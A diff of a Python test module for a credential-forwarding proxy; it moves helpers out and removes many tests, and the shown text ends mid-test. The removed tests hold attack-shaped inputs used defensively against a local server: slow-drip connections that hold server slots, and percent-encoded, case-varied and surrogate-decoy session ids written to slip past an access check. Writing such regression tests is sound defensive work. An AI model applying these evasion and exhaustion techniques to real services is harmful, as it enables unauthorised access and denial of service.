@@ -3,19 +3,14 @@ import base64
 import contextlib
 import http.client
 import io
-import itertools
 import json
 import logging
 import math
 import os
-from dataclasses import replace
 import queue
 import re
-import select
-import shlex
 import shutil
 import socket
-import sqlite3
 import ssl
 import subprocess
 import sys
@@ -26,7 +21,6 @@ import time
 import types
 import unittest
 import urllib.error
-import urllib.parse
 import urllib.request
 from http import HTTPStatus
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -35,15 +29,21 @@ from unittest import mock
 
 import yaml
 
-import api_policy
 import credential_proxy
 import credential_proxy_client
+
+
+# Every install these tests stand up registers no `project_repos` unless a test
+# says otherwise (ProjectRepositoryTest patches its own list). Without this the
+# project list falls through to kubectl, as an unmounted pod's would.
+# A stack, because unittest runs the module fixtures again around a suite one
+# of this module's own tests runs (ServeTestsPutTheSharesBackTest), and a
+# patcher cannot be started twice.
+_NO_PROJECT_REPOS: list = []
+
 import feedback_broker
-import gke_endpoint
-import logging_reads
 import no_live_kubectl
 import providers
-import scope_exclude
 import vcs_broker
 from credential_proxy import (
     MAX_REPOSITORY_LENGTH,
@@ -63,93 +63,18 @@ from credential_proxy import (
     parse_gke_context,
     read_current_context,
 )
-from slack_relay_patch import read_upload
-
-# How long to let a close (or a reset) reach the client before reading the
-# response, in seconds. Loopback needs no more than a few milliseconds; this is
-# padded for a loaded CI runner, and it is only ever waited out once.
-_RESET_SETTLE_SECONDS = 0.5
-
-# How often a test waiting for a server thread's work, such as the line a
-# handler writes as it returns, checks again. The wait ends at a deadline rather
-# than after a settle, since a loaded runner can stall that thread past any
-# fixed sleep.
-_POLL_SECONDS = 0.01
-
-# A request body that cannot sit entirely in the kernel's socket buffers, and so
-# is still being written when a handler that does not read it closes. Below that
-# threshold the write completes, the close is orderly, and the response arrives
-# whether or not the body was drained -- measured on loopback, 1 MiB passes
-# either way and 4 MiB does not. 8 MiB leaves room for a runner tuned higher
-# while staying under AgentAPIProxyHandler.max_request_bytes, above which the
-# handler refuses the request instead of reading it.
-_BODY_LARGER_THAN_SOCKET_BUFFERS = 8 * 1024 * 1024
-
-# A drain deadline short enough to expire inside a test. The handler reads this
-# from the module at call time, so patching it reaches the same timeout branch a
-# stalled client hits in production without waiting out the shipped ten seconds.
-_SHORT_DRAIN_TIMEOUT_SECONDS = 0.25
-
-# How long to wait for the 401 that the drain's deadline releases. Comfortably
-# over _SHORT_DRAIN_TIMEOUT_SECONDS and under the shipped deadline, so a handler
-# that ignored the patch runs out of read budget here instead of passing.
-_STALLED_CLIENT_READ_TIMEOUT_SECONDS = 5
-
-# Profile directories the descriptor test seeds, each with its own state.db.
-# Handles held open across a streamed turn would show here as hundreds of
-# state.db entries, and at 1024 RLIMIT_NOFILE the fleet this stands for ran the
-# broker out of descriptors.
-_FD_TEST_PROFILE_COUNT = 500
-
-# Descriptors a held stream may add over the idle baseline: the client socket,
-# the proxy's accepted side, its upstream connection and the fake upstream's
-# accepted side, with room for the servers' own bookkeeping. An order of
-# magnitude under _FD_TEST_PROFILE_COUNT, so one state.db handle per profile
-# fails it.
-_FD_TEST_ALLOWED_DELTA = 16
-
-# What a state.db descriptor resolves to in the process's descriptor table: the
-# database, or the WAL and shared-memory files a writer leaves beside it.
-_STATE_DB_FD_SUFFIXES = ("state.db", "state.db-wal", "state.db-shm")
-
-# The process's own descriptor table, one symlink per open descriptor.
-_SELF_FD_DIR = Path("/proc/self/fd")
-
-
-def _a_half_closed_peer_reports_a_hang_up() -> bool:
-    """Whether this kernel reports POLLHUP on a socket whose peer shut only its
-    writing half. Linux does not; macOS does."""
-    ours, theirs = socket.socketpair()
-    try:
-        theirs.shutdown(socket.SHUT_WR)
-        poller = select.poll()
-        poller.register(ours, select.POLLIN)
-        return any(events & select.POLLHUP for _, events in poller.poll(0))
-    finally:
-        ours.close()
-        theirs.close()
-
-
-_NEEDS_NO_HANG_UP_FOR_A_HALF_CLOSED_PEER = (
-    "needs a kernel that reports no POLLHUP for a peer that shut only its writing half, as "
-    "Linux does: the broker reads POLLHUP as a caller that is gone, and the test shows that "
-    "the command of a half-closed caller runs to its end"
+from credential_proxy_test_support import (
+    _CLOSE_WAIT_SECONDS,
+    _DRIPPED_HEAD_BYTES,
+    _DRIP_INTERVAL_SECONDS,
+    _FakeClock,
+    _RESET_SETTLE_SECONDS,
+    _SHORT_IDLE_SECONDS,
+    _UNREAD_RESPONSE_BYTES,
+    _drip,
+    _wait_until,
 )
-
-# A state.db busy timeout short enough to wait out inside a test, in seconds.
-# The lookup reads it from the module at call time, so patching it reaches the
-# same lock path a stuck Hermes writer hits without waiting the shipped two
-# seconds per attempt.
-_SHORT_BUSY_TIMEOUT_SECONDS = 0.25
-
-# A body announced in Content-Length but never sent in full. Large enough that
-# the handler is still waiting on it when the client stops, small enough to stay
-# under AgentAPIProxyHandler.max_request_bytes so the drain runs at all.
-_ANNOUNCED_BODY_NEVER_SENT = 1024 * 1024
-
-# Decimal places the fake clock keeps; enough for any poll interval the kill
-# uses, few enough that repeated sums stay exact.
-_FAKE_CLOCK_DECIMALS = 9
+from slack_relay_patch import read_upload
 
 # The Envoy config baked into the broker image, whose credential_runtime
 # breaker is the ceiling LISTEN_BACKLOG is sized to.
@@ -168,1388 +93,19 @@ def setUpModule():
     # the module.
     global _NO_KUBECTL
     _NO_KUBECTL = no_live_kubectl.install()
+    patcher = mock.patch("gitops_workspace.get_project_repo_keys", return_value=[])
+    patcher.start()
+    _NO_PROJECT_REPOS.append(patcher)
 
 
 def tearDownModule():
+    _NO_PROJECT_REPOS.pop().stop()
     _NO_KUBECTL.uninstall()
 
 
 class TestNoLiveKubectl(unittest.TestCase):
     def test_no_test_in_this_module_can_reach_a_cluster(self):
         no_live_kubectl.assert_in_force(self, _NO_KUBECTL)
-
-
-class _FakeClock:
-    """A `time` stand-in for the kill's waits: `sleep` advances `monotonic`.
-
-    `ceiling` is fake seconds; a `sleep` that would carry the clock past it
-    raises instead, so a wait that stopped honouring its bound fails the test
-    with a line naming the cause rather than looping until the runner's own
-    timeout ends the job.
-    """
-
-    def __init__(self, ceiling):
-        self.now = 0.0
-        self.ceiling = ceiling
-
-    def monotonic(self):
-        return self.now
-
-    def sleep(self, seconds):
-        if self.now + seconds > self.ceiling:
-            raise AssertionError(
-                f"still waiting at fake t={self.now:.2f}s, past the "
-                f"{self.ceiling}s ceiling: a wait no longer honours its bound"
-            )
-        # Rounded so that the polls sum to the bound exactly: forty 0.05s
-        # sleeps in binary floating point land a hair past 2.0, and the
-        # deadline computed from there would then buy one poll more or fewer
-        # than the arithmetic says.
-        self.now = round(self.now + seconds, _FAKE_CLOCK_DECIMALS)
-
-
-class AgentAPIProxyTest(unittest.TestCase):
-    def setUp(self):
-        self.received_authorization = ""
-        owner = self
-
-        class UpstreamHandler(BaseHTTPRequestHandler):
-            protocol_version = "HTTP/1.1"
-
-            def do_GET(self):  # noqa: N802
-                owner.received_authorization = self.headers.get("Authorization", "")
-                if self.path == "/stream":
-                    first = b"event: run.started\ndata: {\"seq\": 1}\n\n"
-                    second = b"event: done\ndata: {}\n\n"
-                    self.send_response(200)
-                    self.send_header("Content-Type", "text/event-stream")
-                    self.send_header("Transfer-Encoding", "chunked")
-                    self.end_headers()
-                    self.wfile.write(f"{len(first):x}\r\n".encode("ascii") + first + b"\r\n")
-                    self.wfile.flush()
-                    owner.second_chunk_released = owner.release_second_chunk.wait(timeout=30)
-                    self.wfile.write(f"{len(second):x}\r\n".encode("ascii") + second + b"\r\n0\r\n\r\n")
-                    self.wfile.flush()
-                    return
-                body = b"a" * _UNREAD_RESPONSE_BYTES if self.path == "/big" else b"proxied"
-                self.send_response(200)
-                self.send_header("Content-Length", str(len(body)))
-                self.end_headers()
-                with contextlib.suppress(OSError):  # the cut-response test's door closes mid-body
-                    self.wfile.write(body)
-
-            def do_POST(self):  # noqa: N802
-                length = int(self.headers.get("Content-Length", "0"))
-                if length:
-                    self.rfile.read(length)
-                self.do_GET()
-
-            def log_message(self, _message, *_args):
-                return
-
-        self.release_second_chunk = threading.Event()
-        self.second_chunk_released = False
-        self.workspace_dir = tempfile.TemporaryDirectory()
-        self.upstream = ThreadingHTTPServer(("127.0.0.1", 0), UpstreamHandler)
-        AgentAPIProxyHandler.external_key = "external-secret"
-        AgentAPIProxyHandler.upstream_key = "internal-sentinel"
-        AgentAPIProxyHandler.upstream_port = self.upstream.server_port
-        AgentAPIProxyHandler.workspace_root = self.workspace_dir.name
-        self.proxy = ThreadingHTTPServer(("127.0.0.1", 0), AgentAPIProxyHandler)
-        for server in (self.upstream, self.proxy):
-            threading.Thread(target=server.serve_forever, daemon=True).start()
-
-    def tearDown(self):
-        self.proxy.shutdown()
-        self.upstream.shutdown()
-        self.proxy.server_close()
-        self.upstream.server_close()
-        self.workspace_dir.cleanup()
-
-    def test_a_silent_connection_to_the_door_is_closed_at_the_idle_timeout_and_frees_its_slot(self):
-        # The door shares the capped server classes: a peer that connects and
-        # sends nothing must give its thread, and its slot under the cap,
-        # back at KEEPALIVE_IDLE_SECONDS rather than hold them for as long as
-        # it keeps the connection open. The window is _DOOR_IDLE_SECONDS, not
-        # _SHORT_IDLE_SECONDS: the refused peer below connects after a settle,
-        # and must do so while the silent one is still inside its window.
-        with mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _DOOR_IDLE_SECONDS):
-            door = credential_proxy.ThreadingTCPHTTPServer(("127.0.0.1", 0), AgentAPIProxyHandler, max_threads=1)
-            threading.Thread(target=door.serve_forever, daemon=True).start()
-            self.addCleanup(door.server_close)
-            self.addCleanup(door.shutdown)
-            silent = socket.create_connection(("127.0.0.1", door.server_port), timeout=_CLOSE_WAIT_SECONDS)
-            self.addCleanup(silent.close)
-            time.sleep(_RESET_SETTLE_SECONDS)
-            # The one slot is held: the next connection is refused with the cap's 503.
-            with socket.create_connection(("127.0.0.1", door.server_port), timeout=_CLOSE_WAIT_SECONDS) as refused:
-                response = http.client.HTTPResponse(refused)
-                response.begin()
-                self.assertEqual(503, response.status)
-            self.assertEqual(b"", silent.recv(1), "the silent connection was not closed")
-            time.sleep(_RESET_SETTLE_SECONDS)
-            # The slot is back: a request is served.
-            connection = http.client.HTTPConnection("127.0.0.1", door.server_port, timeout=_CLOSE_WAIT_SECONDS)
-            self.addCleanup(connection.close)
-            connection.request("GET", "/health", headers={"Authorization": "Bearer external-secret"})
-            self.assertEqual(200, connection.getresponse().status)
-
-    def test_a_peer_that_drips_its_request_head_is_closed_at_the_window_and_frees_its_slot(self):
-        # The window bounds the whole request head, not each read of it: a
-        # peer that sends one byte of its request line inside every per-read
-        # timeout would otherwise hold its thread, and its slot under the
-        # cap, for as long as it kept dripping, and enough of them lock the
-        # door for every other pod in the namespace.
-        with mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _DOOR_IDLE_SECONDS):
-            door = credential_proxy.ThreadingTCPHTTPServer(("127.0.0.1", 0), AgentAPIProxyHandler, max_threads=1)
-            threading.Thread(target=door.serve_forever, daemon=True).start()
-            self.addCleanup(door.server_close)
-            self.addCleanup(door.shutdown)
-            dripping = socket.create_connection(("127.0.0.1", door.server_port), timeout=_CLOSE_WAIT_SECONDS)
-            self.addCleanup(dripping.close)
-            stop = threading.Event()
-            self.addCleanup(stop.set)
-            _drip(dripping, b"GET /" + b"a" * _DRIPPED_HEAD_BYTES, stop)
-            time.sleep(_RESET_SETTLE_SECONDS)
-            # Inside the window the one slot is held: the next connection is refused.
-            with socket.create_connection(("127.0.0.1", door.server_port), timeout=_CLOSE_WAIT_SECONDS) as refused:
-                response = http.client.HTTPResponse(refused)
-                response.begin()
-                self.assertEqual(503, response.status)
-            # At the window the dripping connection is closed, still dripping
-            # (EOF, or a reset for the bytes the close left unread), and the
-            # slot is back.
-            started = time.monotonic()
-            try:
-                self.assertEqual(b"", dripping.recv(1), "the dripping connection was not closed")
-            except ConnectionResetError:
-                pass
-            self.assertLess(time.monotonic() - started, _CLOSE_WAIT_SECONDS)
-            time.sleep(_RESET_SETTLE_SECONDS)
-            connection = http.client.HTTPConnection("127.0.0.1", door.server_port, timeout=_CLOSE_WAIT_SECONDS)
-            self.addCleanup(connection.close)
-            connection.request("GET", "/health", headers={"Authorization": "Bearer external-secret"})
-            self.assertEqual(200, connection.getresponse().status)
-
-    def test_an_idle_door_connection_is_a_debug_line_not_an_access_log_line(self):
-        # The stdlib reports the idle timeout through log_error, which on
-        # the door went to log_message: an INFO line shaped like an access
-        # log entry for every peer that connected and sent nothing.
-        with mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _SHORT_IDLE_SECONDS):
-            with self.assertLogs(credential_proxy.LOGGER, level="DEBUG") as logs:
-                with socket.create_connection(("127.0.0.1", self.proxy.server_port), timeout=_CLOSE_WAIT_SECONDS) as silent:
-                    self.assertEqual(b"", silent.recv(1), "the silent connection was not closed")
-                time.sleep(_RESET_SETTLE_SECONDS)  # the handler thread logs after the close
-        self.assertFalse(
-            any(credential_proxy.IDLE_CLOSE_LOG_PREFIX in line for line in logs.output), logs.output
-        )
-        self.assertFalse(any(line.startswith("INFO:") for line in logs.output), logs.output)
-        self.assertTrue(any(line.startswith("DEBUG:") and "closed idle" in line for line in logs.output), logs.output)
-
-    def test_a_peer_that_stops_reading_a_proxied_body_is_logged_as_a_cut_response_not_an_upstream_failure(self):
-        # The door's connection carries the same socket timeout as the
-        # credentialed handler's, so a peer that stops reading a proxied body
-        # for the window ends the write with a TimeoutError. That is the
-        # downstream side, not "PlatformAgent API upstream request failed"
-        # with a traceback, which the one catch around the relay loop would
-        # otherwise say of it; the upstream here answers in full.
-        with mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _SHORT_IDLE_SECONDS):
-            with self.assertLogs(credential_proxy.LOGGER, level="DEBUG") as logs:
-                with socket.create_connection(("127.0.0.1", self.proxy.server_port), timeout=_CLOSE_WAIT_SECONDS) as unread:
-                    unread.sendall(b"GET /big HTTP/1.1\r\nHost: door\r\nAuthorization: Bearer external-secret\r\n\r\n")
-                    deadline = time.monotonic() + _CLOSE_WAIT_SECONDS
-                    while not any("not read by the peer" in line for line in logs.output):
-                        if time.monotonic() > deadline:
-                            self.fail(f"the cut response was not logged: {logs.output}")
-                        time.sleep(0.1)
-                time.sleep(_RESET_SETTLE_SECONDS)  # the handler thread finishes logging after the close
-        cut = [line for line in logs.output if "not read by the peer" in line]
-        self.assertEqual(1, len(cut), logs.output)
-        self.assertTrue(cut[0].startswith("WARNING:") and "type=TimeoutError" in cut[0], cut[0])
-        self.assertFalse(any("upstream request failed" in line for line in logs.output), logs.output)
-        self.assertFalse(any("Traceback" in line for line in logs.output), logs.output)
-
-    def _seed_state_db_sessions(self, rows, profile=None):
-        import sqlite3
-
-        base = Path(self.workspace_dir.name)
-        if profile:
-            base = base / "profiles" / profile
-            base.mkdir(parents=True, exist_ok=True)
-        db_path = base / "state.db"
-        with contextlib.closing(sqlite3.connect(db_path)) as conn:
-            conn.execute(
-                "CREATE TABLE IF NOT EXISTS sessions ("
-                "id TEXT PRIMARY KEY, "
-                "parent_session_id TEXT, "
-                "end_reason TEXT, "
-                "model_config TEXT"
-                ")"
-            )
-            for sid, parent_id, end_reason in rows:
-                conn.execute(
-                    "INSERT OR REPLACE INTO sessions (id, parent_session_id, end_reason) VALUES (?, ?, ?)",
-                    (sid, parent_id, end_reason),
-                )
-            conn.commit()
-
-    def test_replaces_external_api_key_before_forwarding(self):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/health",
-            headers={"Authorization": "Bearer external-secret"},
-        )
-        with urllib.request.urlopen(request) as response:
-            self.assertEqual(b"proxied", response.read())
-        self.assertEqual("Bearer internal-sentinel", self.received_authorization)
-
-    def test_rejects_invalid_external_api_key(self):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/health",
-            headers={"Authorization": "Bearer wrong"},
-        )
-        with self.assertRaises(urllib.error.HTTPError) as raised:
-            urllib.request.urlopen(request)
-        self.assertEqual(401, raised.exception.code)
-        self.assertEqual("", self.received_authorization)
-
-    def test_refuses_bridge_a2a_session_paths_and_headers(self):
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-victim", None, "compression"),
-                ("20261022_120000_child1", "a2a-ctx-victim", "compression"),
-                ("20261022_120500_child2", "20261022_120000_child1", None),
-            ]
-        )
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-prof-victim", None, "compression"),
-                ("20261022_121000_profchild", "a2a-ctx-prof-victim", None),
-            ],
-            profile="chat",
-        )
-        for path, extra_headers, payload in (
-            ("/api/sessions/a2a-ctx-victim/chat", {}, b"{}"),
-            ("/api/sessions/a2a-ctx-victim/chat/stream", {}, b"{}"),
-            ("/api/sessions/a2a-ctx-victim", {}, b"{}"),
-            ("/api/sessions/%612a-ctx-victim/chat", {}, b"{}"),
-            ("/p/default/api/sessions/a2a-ctx-victim/chat", {}, b"{}"),
-            ("/v1/chat/completions", {"X-Hermes-Session-Id": "a2a-ctx-victim"}, b"{}"),
-            ("/v1/responses", {"X-Hermes-Session-Key": "a2a-ctx-victim"}, b"{}"),
-            (
-                "/v1/runs",
-                {"Content-Type": "application/json"},
-                b'{"session_id": "a2a-ctx-victim", "input": "hi"}',
-            ),
-            (
-                "/p/default/v1/runs",
-                {"Content-Type": "application/json"},
-                b'{"session_id": "%612a-ctx-victim", "input": "hi"}',
-            ),
-            (
-                "/api/sessions/20261022_120000_child1/chat",
-                {},
-                b"{}",
-            ),
-            (
-                "/api/sessions/20261022_120500_child2/chat/stream",
-                {},
-                b"{}",
-            ),
-            (
-                "/p/chat/api/sessions/20261022_121000_profchild/chat",
-                {},
-                b"{}",
-            ),
-            (
-                "/v1/chat/completions",
-                {"X-Hermes-Session-Id": "20261022_120500_child2"},
-                b"{}",
-            ),
-            (
-                "/v1/runs",
-                {"Content-Type": "application/json"},
-                b'{"session_id": "20261022_120500_child2", "input": "hi"}',
-            ),
-        ):
-            with self.subTest(path=path, headers=extra_headers, payload=payload):
-                self.received_authorization = ""
-                headers = {"Authorization": "Bearer external-secret", **extra_headers}
-                request = urllib.request.Request(
-                    f"http://127.0.0.1:{self.proxy.server_port}{path}",
-                    headers=headers,
-                    data=payload,
-                    method="POST",
-                )
-                with self.assertRaises(urllib.error.HTTPError) as raised:
-                    urllib.request.urlopen(request)
-                self.assertEqual(403, raised.exception.code)
-                self.assertEqual("", self.received_authorization)
-
-    def test_refuses_bridge_session_ids_in_any_top_level_body_key(self):
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-body", None, "compression"),
-                ("20261029_090000_bodychild", "a2a-ctx-body", None),
-            ]
-        )
-        id_keys = ("id", "session_id", "sessionId", "gateway_session_key")
-        body_keys = (*id_keys, "conversation", "previous_response_id", "other")
-        for key in body_keys:
-            for value in ("a2a-ctx-body", "A2A-ctx-body", "%612a-ctx-body", "20261029_090000_bodychild"):
-                with self.subTest(key=key, value=value):
-                    self.received_authorization = ""
-                    request = urllib.request.Request(
-                        f"http://127.0.0.1:{self.proxy.server_port}/v1/runs",
-                        headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-                        data=json.dumps({key: value, "input": "hi"}).encode(),
-                        method="POST",
-                    )
-                    with self.assertRaises(urllib.error.HTTPError) as raised:
-                        urllib.request.urlopen(request)
-                    self.assertEqual(403, raised.exception.code)
-                    self.assertEqual("", self.received_authorization)
-        for key in id_keys:
-            with self.subTest(key=key, value=7):
-                request = urllib.request.Request(
-                    f"http://127.0.0.1:{self.proxy.server_port}/v1/runs",
-                    headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-                    data=json.dumps({key: 7}).encode(),
-                    method="POST",
-                )
-                with self.assertRaises(urllib.error.HTTPError) as raised:
-                    urllib.request.urlopen(request)
-                self.assertEqual(403, raised.exception.code)
-
-    def test_refuses_a_body_with_more_short_strings_than_it_checks(self):
-        for count, refused in ((256, False), (257, True)):
-            with self.subTest(count=count):
-                self.received_authorization = ""
-                body = {f"k{i}": f"v{i}" for i in range(count)}
-                request = urllib.request.Request(
-                    f"http://127.0.0.1:{self.proxy.server_port}/v1/runs",
-                    headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-                    data=json.dumps(body).encode(),
-                    method="POST",
-                )
-                if refused:
-                    with self.assertRaises(urllib.error.HTTPError) as raised:
-                        urllib.request.urlopen(request)
-                    self.assertEqual(403, raised.exception.code)
-                    self.assertEqual("", self.received_authorization)
-                else:
-                    with urllib.request.urlopen(request) as response:
-                        self.assertEqual(b"proxied", response.read())
-
-    def test_one_request_opens_each_state_db_once(self):
-        self._seed_state_db_sessions([("plain-parent", None, None)])
-        self._seed_state_db_sessions([("plain-prof-parent", None, None)], profile="chat")
-        opened = []
-        real = credential_proxy.AgentAPIProxyHandler._open_bridge_session_db.__func__
-
-        def counting(cls, db_path):
-            opened.append(Path(db_path))
-            return real(cls, db_path)
-
-        with mock.patch.object(
-            credential_proxy.AgentAPIProxyHandler, "_open_bridge_session_db", classmethod(counting)
-        ):
-            request = urllib.request.Request(
-                f"http://127.0.0.1:{self.proxy.server_port}/api/sessions/plain-parent/chat",
-                headers={
-                    "Authorization": "Bearer external-secret",
-                    "Content-Type": "application/json",
-                    "X-Hermes-Session-Id": "plain-parent",
-                },
-                data=json.dumps({"message": "hi", "note": "plain-other"}).encode(),
-                method="POST",
-            )
-            with urllib.request.urlopen(request) as response:
-                self.assertEqual(b"proxied", response.read())
-        root = Path(self.workspace_dir.name)
-        self.assertEqual(
-            sorted([root / "state.db", root / "profiles" / "chat" / "state.db"]),
-            sorted(opened),
-        )
-
-    def _fd_targets(self):
-        targets = []
-        for entry in _SELF_FD_DIR.iterdir():
-            try:
-                targets.append(os.readlink(entry))
-            except OSError:
-                # The listing's own descriptor, or one closed meanwhile.
-                continue
-        return targets
-
-    @unittest.skipUnless(_SELF_FD_DIR.is_dir(), "needs the process's descriptor table")
-    def test_a_held_stream_holds_no_state_db_descriptor_at_fleet_scale(self):
-        # The issue's shape: hundreds of profiles, one streamed turn, a body
-        # string short enough to be checked as a session id. The check may open
-        # every state.db, but one at a time, and none may still be open while
-        # the upstream's frames are held.
-        self._seed_state_db_sessions([("plain-parent", None, None)])
-        root = Path(self.workspace_dir.name)
-        for index in range(_FD_TEST_PROFILE_COUNT):
-            profile_dir = root / "profiles" / f"cluster-{index:04d}"
-            profile_dir.mkdir(parents=True)
-            shutil.copyfile(root / "state.db", profile_dir / "state.db")
-
-        lock = threading.Lock()
-        counts = {"open": 0, "peak": 0, "total": 0}
-        real_connect = sqlite3.connect
-
-        class TrackedConnection:
-            def __init__(self, conn):
-                self._conn = conn
-
-            def __getattr__(self, name):
-                return getattr(self._conn, name)
-
-            def close(self):
-                with lock:
-                    counts["open"] -= 1
-                self._conn.close()
-
-        def tracking_connect(*args, **kwargs):
-            conn = real_connect(*args, **kwargs)
-            with lock:
-                counts["open"] += 1
-                counts["total"] += 1
-                counts["peak"] = max(counts["peak"], counts["open"])
-            return TrackedConnection(conn)
-
-        baseline = len(self._fd_targets())
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/stream",
-            headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-            data=json.dumps({"message": "hi", "note": "plain-other"}).encode(),
-            method="POST",
-        )
-        with mock.patch.object(credential_proxy.sqlite3, "connect", tracking_connect):
-            with urllib.request.urlopen(request, timeout=30) as response:
-                self.assertEqual(b"event: run.started\n", response.readline())
-                held = self._fd_targets()
-                self.release_second_chunk.set()
-                rest = response.read()
-        self.assertTrue(self.second_chunk_released)
-        self.assertIn(b"event: done\n", rest)
-        self.assertEqual([], [target for target in held if target.endswith(_STATE_DB_FD_SUFFIXES)])
-        self.assertLessEqual(len(held) - baseline, _FD_TEST_ALLOWED_DELTA)
-        self.assertEqual(_FD_TEST_PROFILE_COUNT + 1, counts["total"])
-        self.assertEqual(1, counts["peak"])
-        self.assertEqual(0, counts["open"])
-
-    def test_a_locked_state_db_costs_one_busy_timeout_per_request(self):
-        # A writer holding an exclusive lock on a rollback-journal state.db
-        # makes every read on it wait out the busy timeout. The first such
-        # failure ends the file's visit: four candidate ids cost one timeout,
-        # not four. The request is then forwarded, which is the answer an
-        # unreadable file has always had at this door.
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-locked", None, "compression"),
-                ("20261101_100000_lockedchild", "a2a-ctx-locked", None),
-            ]
-        )
-        writer = sqlite3.connect(Path(self.workspace_dir.name) / "state.db")
-        self.addCleanup(writer.close)
-        writer.execute("BEGIN EXCLUSIVE")
-        self.addCleanup(writer.rollback)
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/api/sessions/cand-path/chat",
-            headers={
-                "Authorization": "Bearer external-secret",
-                "Content-Type": "application/json",
-                "X-Hermes-Session-Id": "cand-header",
-            },
-            data=json.dumps({"session_id": "20261101_100000_lockedchild", "note": "cand-note"}).encode(),
-            method="POST",
-        )
-        with mock.patch.object(credential_proxy, "AGENT_API_STATE_DB_BUSY_TIMEOUT_SECONDS", _SHORT_BUSY_TIMEOUT_SECONDS):
-            started = time.monotonic()
-            with urllib.request.urlopen(request, timeout=10) as response:
-                self.assertEqual(b"proxied", response.read())
-            elapsed = time.monotonic() - started
-        # At least one timeout: the lock was hit. Under two: it was hit once,
-        # where a per-candidate wait would have cost four.
-        self.assertGreaterEqual(elapsed, _SHORT_BUSY_TIMEOUT_SECONDS * 0.9)
-        self.assertLess(elapsed, _SHORT_BUSY_TIMEOUT_SECONDS * 2)
-
-    def test_an_unbindable_candidate_does_not_end_a_state_db_visit(self):
-        # A lone surrogate (what a JSON `\ud800` escape decodes to) cannot be
-        # bound as a query parameter, so testing it raises before any read.
-        # That is the id's own failure, not the file's: the child beside it
-        # is still tested whichever order the ids iterate in. An ordered list
-        # pins the order the request's set would leave to chance.
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-decoy", None, "compression"),
-                ("20261101_110000_decoychild", "a2a-ctx-decoy", None),
-            ]
-        )
-        decoy = "\ud800decoy"
-        child = "20261101_110000_decoychild"
-        names_child = credential_proxy.AgentAPIProxyHandler._names_bridge_session_child
-        self.assertTrue(names_child([decoy, child], self.workspace_dir.name))
-        self.assertTrue(names_child([child, decoy], self.workspace_dir.name))
-        self.assertFalse(names_child([decoy], self.workspace_dir.name))
-
-    def test_refuses_a_bridge_child_hidden_among_unbindable_body_decoys(self):
-        # The request shape of the bypass: the most short strings the check
-        # reads, all but one of them unbindable, and the bridge child under a
-        # named key. Whichever id iterates first, the request is refused and
-        # nothing reaches upstream.
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-hidden", None, "compression"),
-                ("20261101_120000_hiddenchild", "a2a-ctx-hidden", None),
-            ]
-        )
-        body = {f"k{i}": f"\ud800{i}" for i in range(credential_proxy.AGENT_API_MAX_CHECKED_BODY_STRINGS - 1)}
-        body["session_id"] = "20261101_120000_hiddenchild"
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.proxy.server_port}/v1/runs",
-            headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-            data=json.dumps(body).encode(),
-            method="POST",
-        )
-        with self.assertRaises(urllib.error.HTTPError) as raised:
-            urllib.request.urlopen(request)
-        self.assertEqual(403, raised.exception.code)
-        self.assertEqual("", self.received_authorization)
-
-    def test_free_text_body_keys_are_forwarded_and_never_looked_up(self):
-        # A chat message that happens to equal a bridge child's id is message
-        # text: it is forwarded, and it never reaches a state.db query. The
-        # named id beside it is looked up, which is how the recorder proves
-        # the request queried at all.
-        self._seed_state_db_sessions(
-            [
-                ("a2a-ctx-free", None, "compression"),
-                ("20261101_090000_freechild", "a2a-ctx-free", None),
-            ]
-        )
-        looked_up = []
-        real = credential_proxy.AgentAPIProxyHandler._descends_from_bridge_session
-
-        def recording(conn, sid):
-            looked_up.append(sid)
-            return real(conn, sid)
-
-        with mock.patch.object(
-            credential_proxy.AgentAPIProxyHandler, "_descends_from_bridge_session", staticmethod(recording)
-        ):
-            for key in credential_proxy.AGENT_API_FREE_TEXT_BODY_KEYS:
-                with self.subTest(key=key):
-                    self.received_authorization = ""
-                    looked_up.clear()
-                    request = urllib.request.Request(
-                        f"http://127.0.0.1:{self.proxy.server_port}/v1/runs",
-                        headers={"Authorization": "Bearer external-secret", "Content-Type": "application/json"},
-                        data=json.dumps({key: "20261101_090000_freechild", "session_id": "web-console-free"}).encode(),
-                        method="POST",
-                    )
-                    with urllib.request.urlopen(request) as response:
-                        self.assertEqual(b"proxied", response.read())
-                    self.assertEqual("Bearer internal-sentinel", self.received_authorization)
-                    self.assertEqual(["web-console-free"], looked_up)
-
-    def test_allows_body_keys_that_name_no_bridge_session(self):
-        for path, body in (
-            ("/api/sessions", {"id": "web-console-abc", "title": "Web console abc"}),
-            ("/v1/responses", {"conversation": "run-42", "input": "status of a2a-ctx-body?"}),
-            ("/v1/responses", {"input": "hi", "note": "a2a-" + "x" * 300}),
-            ("/api/sessions/web-console-abc/chat", {"message": "a2a-x"}),
-            ("/v1/responses", {"input": "a2a-x"}),
-            ("/v1/responses", {"input": "hi", "instructions": "A2A-x"}),
-            ("/api/sessions", {"session_id": "web-console-abc", "title": "a2a-x"}),
-            ("/api/sessions", {"session_id": "web-console-abc", "system_prompt": "a2a-x"}),
-            ("/api/sessions/web-console-abc/chat", {"message": "hi", "system_message": "a2a-x"}),
-            ("/v1/runs/run-1/steer", {"text": "a2a-x"}),
-            ("/api/jobs", {"name": "a2a-x", "prompt": "a2a-x"}),
-            ("/v1/runs", {"session_id": "plain", "input": "hi", "stream": True, "limit": 3}),
-        ):
-            with self.subTest(path=path, body=body):
-                self.received_authorization = ""
